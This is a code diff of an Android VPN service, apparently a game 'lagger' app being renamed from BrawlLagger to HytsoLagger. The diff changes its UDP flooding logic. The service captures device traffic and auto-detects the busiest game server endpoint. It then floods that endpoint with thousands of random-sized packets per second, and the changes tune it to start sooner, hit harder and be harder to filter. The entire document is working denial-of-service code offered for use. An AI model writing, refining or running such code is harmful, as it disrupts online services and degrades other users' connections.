@@ -51,16 +51,19 @@ public class OverlayService extends VpnService {
     private volatile boolean up = false;
     private volatile boolean auto = true;
     private volatile InetSocketAddress tgt;
+    private volatile String pendingKey = null;
+    private volatile long pendingAt = 0;
+    private volatile long lastStop = 0;
     private volatile long uPkts = 0;
     private volatile long rPkts = 0;
     private volatile long lastReply = 0;
     private int level = 2;
     private static final String[] NAMES = {"SOFT", "MED", "HARD"};
-    private static final int[] PPS = {6000, 20000, 60000};
-    private static final int[] ON = {700, 1000, 1500};
-    private static final int[] OFF = {250, 60, 0};
-    private static final int[] SIZE = {1300, 1400, 1472};
-    private static final int[] THREADS = {3, 5, 7};
+    private static final int[] PPS = {8000, 25000, 60000};
+    private static final int[] ON = {600, 1000, 2500};
+    private static final int[] OFF = {200, 150, 400};
+    private static final int[] MAXSZ = {500, 1000, 1472};
+    private static final int[] THREADS = {3, 6, 8};
 
     static class Flow {
         Socket s;
@@ -78,10 +81,10 @@ public class OverlayService extends VpnService {
         });
         try {
             NotificationManager nm = getSystemService(NotificationManager.class);
-            nm.createNotificationChannel(new NotificationChannel("lag", "Lagger", NotificationManager.IMPORTANCE_LOW));
+            nm.createNotificationChannel(new NotificationChannel("lag", "HytsoLagger", NotificationManager.IMPORTANCE_LOW));
             Notification n = new Notification.Builder(this, "lag")
-                    .setContentTitle("BrawlLagger")
-                    .setContentText("Blackout attivo: zero pause")
+                    .setContentTitle("HytsoLagger")
+                    .setContentText("Ultra: parte al primo pacchetto")
                     .setSmallIcon(android.R.drawable.sym_def_app_icon)
                     .build();
             try { startForeground(1, n); } catch (Exception e) { }
@@ -110,7 +113,7 @@ public class OverlayService extends VpnService {
         if (up) return;
         try {
             Builder b = new Builder();
-            b.setSession("BrawlLagger");
+            b.setSession("HytsoLagger");
             b.addAddress("10.8.0.2", 32);
             b.addRoute("0.0.0.0", 0);
             b.addDnsServer("1.1.1.1");
@@ -138,7 +141,7 @@ public class OverlayService extends VpnService {
             }).start();
             new Thread(() -> {
                 while (up) {
-                    try { Thread.sleep(500); } catch (Exception e) { break; }
+                    try { Thread.sleep(400); } catch (Exception e) { break; }
                     ui();
                 }
             }).start();
@@ -156,7 +159,8 @@ public class OverlayService extends VpnService {
         int hi = 0, lo = 0;
         long started = 0;
         while (up) {
-            try { Thread.sleep(250); } catch (Exception e) { break; }
+            try { Thread.sleep(60); } catch (Exception e) { break; }
+            long now = System.currentTimeMillis();
             String t = best();
             int c = cnt(t);
             if (!auto) {
@@ -166,21 +170,28 @@ public class OverlayService extends VpnService {
                 continue;
             }
             if (!running) {
-                if (c >= 12) hi++; else hi = 0;
-                if (hi >= 2) {
+                boolean cool = now - lastStop > 1500L;
+                boolean instant = pendingKey != null && now - pendingAt < 500L && cnt(pendingKey) >= 2;
+                if (instant) hi = 3;
+                else if (c >= 4) hi++;
+                else hi = 0;
+                if (hi >= 2 && cool) {
                     hi = 0;
                     lo = 0;
+                    pendingKey = null;
                     running = true;
-                    started = System.currentTimeMillis();
-                    lastReply = System.currentTimeMillis();
+                    started = now;
+                    lastReply = now;
                     ui();
                     new Thread(this::flood).start();
                 }
             } else {
-                if (c < 5) lo++; else lo = 0;
-                if (lo >= 12 || System.currentTimeMillis() - started > 420000L) {
+                if (c < 2) lo++; else lo = 0;
+                boolean minDone = now - started > 3000L;
+                if ((minDone && lo >= 100) || now - started > 420000L) {
                     lo = 0;
                     running = false;
+                    lastStop = now;
                     ui();
                 }
             }
@@ -212,11 +223,15 @@ public class OverlayService extends VpnService {
         String dip = ip4(b, 16);
         int pl = len - ihl - 8;
         if (pl <= 0) return;
+        String key = dip + ":" + dp;
         if (dp >= 1024 && dp != 1900 && dp != 5353 && dp != 3478 && dp != 3479 && dp != 3480 && dp != 3481) {
-            hits.merge(dip + ":" + dp, 1, Integer::sum);
+            if (!hits.containsKey(key)) {
+                pendingKey = key;
+                pendingAt = System.currentTimeMillis();
+            }
+            hits.merge(key, 1, Integer::sum);
         }
         byte[] data = Arrays.copyOfRange(b, ihl + 8, len);
-        String key = dip + ":" + dp;
         DatagramSocket ds = socks.get(key);
         if (ds == null) {
             try {
@@ -377,20 +392,15 @@ public class OverlayService extends VpnService {
         }
         String last = null;
         while (running) {
-            try { Thread.sleep(200); } catch (Exception e) { break; }
+            try { Thread.sleep(150); } catch (Exception e) { break; }
             String t = best();
-            if (t == null) {
-                tgt = null;
-                last = null;
-                continue;
-            }
+            if (t == null) continue;
             if (!t.equals(last)) {
                 last = t;
                 tgt = parse(t);
                 ui();
             }
         }
-        tgt = null;
         for (Thread t : ts) { try { t.join(600); } catch (Exception e) { } }
         running = false;
         ui();
@@ -411,16 +421,23 @@ public class OverlayService extends VpnService {
             ds = new DatagramSocket();
             protect(ds);
             ds.setSendBufferSize(1 << 20);
-            byte[] p = new byte[SIZE[level]];
-            new Random().nextBytes(p);
-            int per = Math.max(1, PPS[level] / THREADS[level] / 200);
+            Random rnd = new Random();
+            int max = MAXSZ[level];
+            int per = Math.max(1, PPS[level] / THREADS[level] / 250);
             while (running) {
                 InetSocketAddress a = tgt;
-                if (a == null) { Thread.sleep(40); continue; }
-                long end = System.currentTimeMillis() + ON[level];
+                if (a == null) { Thread.sleep(30); continue; }
+                long start = System.currentTimeMillis();
+                long end = start + ON[level];
                 while (System.currentTimeMillis() < end && running) {
-                    for (int i = 0; i < per; i++) ds.send(new DatagramPacket(p, p.length, a));
-                    Thread.sleep(5);
+                    int n = (System.currentTimeMillis() - start < 400) ? per * 2 : per;
+                    for (int i = 0; i < n; i++) {
+                        int sz;
+                        if (rnd.nextInt(100) < 65) sz = 90 + rnd.nextInt(260);
+                        else sz = 350 + rnd.nextInt(Math.max(1, max - 350));
+                        ds.send(new DatagramPacket(new byte[sz], sz, a));
+                    }
+                    Thread.sleep(4);
                 }
                 if (!running) break;
                 if (OFF[level] > 0) {
@@ -437,7 +454,7 @@ public class OverlayService extends VpnService {
 
     private String best() {
         String b = null;
-        int m = 3;
+        int m = 1;
         for (Map.Entry<String, Integer> e : hits.entrySet()) {
             Integer v = e.getValue();
             if (v != null && v > m) { m = v; b = e.getKey(); }
